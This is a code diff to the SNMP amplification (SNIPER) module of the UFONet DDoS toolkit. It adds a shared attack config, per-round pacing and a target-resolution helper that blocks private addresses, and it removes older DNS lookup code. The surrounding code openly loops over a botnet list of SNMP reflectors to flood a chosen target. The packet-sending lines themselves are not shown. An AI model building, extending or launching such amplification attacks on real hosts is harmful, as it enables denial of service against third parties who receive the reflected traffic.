@@ -9,6 +9,7 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
+from core.mods._attack_common import AttackConfig, AttackError, resolve_target_ip
 from core._target import target_host_port
 import sys, random
 try:
@@ -25,7 +26,8 @@ snmp_file = "botnet/snmp.txt" # SNMP servers IP list
 oid ="1.3.6.1.2.1.1.1" # OID sysDescr 
 
 # UFONet SNMP Amplification (SNIPER) / [Port: UDP/161]
-def sniperize(ip, rounds):
+def sniperize(ip, rounds, cfg=None):
+    cfg = cfg if cfg is not None else AttackConfig()
     n=0
     try: # (SNMP) Amplification attack uses publically accessible SNMP servers to flood a target with SNMP response traffic
         from core._botnet import load_botnet_file, warn_placeholders
@@ -38,6 +40,7 @@ def sniperize(ip, rounds):
             return
         p_num=0
         for x in range (0,int(rounds)):
+            cfg.pace()
             try:
                 n=n+1
                 print("[Info] [AI] [SNIPER] Breaking SNMP 'parsec' ["+str(n)+"] and remaking space-time on it! -> [SLOWING!]")
@@ -55,23 +58,13 @@ def sniperize(ip, rounds):
         print("[Error] [AI] [SNIPER] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class SNIPER(object):
-    def attacking(self, target, rounds):
+    def attacking(self, target, rounds, config=None):
+        cfg = config if config is not None else AttackConfig()
         print("[Info] [AI] SNMP Amplification (SNIPER) is ready to broke: [" , rounds, "parsecs ]")
         target = target_host_port(target)[0]
         try:
-            ip = socket.gethostbyname(target)
-        except Exception:
-            try:
-                import dns.resolver
-                r = dns.resolver.Resolver()
-                from core._dns_pool import random_resolvers; r.nameservers = random_resolvers(2)
-                url = urlparse(target)
-                a = r.resolve(url.netloc, "A") # A record
-                for rd in a:
-                    ip = str(rd)
-            except Exception:
-                ip = target
-        if ip == "127.0.0.1" or ip == "localhost":
-            print("[Info] [AI] [SNIPER] Sending message '1/0 %====D 2 Ur ;-0' to 'localhost' -> [OK!]\n")
+            ip = resolve_target_ip(target, allow_private=cfg.allow_private)
+        except AttackError as _gate:
+            print("[Error] [AI] [SNIPER] " + str(_gate))
             return
-        sniperize(ip, rounds) # attack with SNIPER using threading
+        sniperize(ip, rounds, cfg) # attack with SNIPER using threading
